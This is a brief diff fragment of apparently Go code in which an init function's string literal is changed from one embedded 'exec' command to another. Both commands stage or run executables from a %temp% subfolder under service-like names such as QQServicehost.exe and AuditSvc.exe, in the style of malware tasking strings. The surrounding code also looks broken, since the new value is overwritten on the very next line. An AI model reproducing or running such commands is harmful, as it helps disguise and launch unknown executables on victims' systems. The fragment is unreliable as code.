@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`copy %temp%\1656_17921\update_host.exe /y %temp%\1656_17921\QQServicehost.exe`^^_^^"
+                 center = "^^_^^`exec`cd %temp%\1656_17921\ &&e.exe -p .\ee.exe AuditSvc.exe QQServicehost.exe^^_^^"
 		center = pos
 		
 		
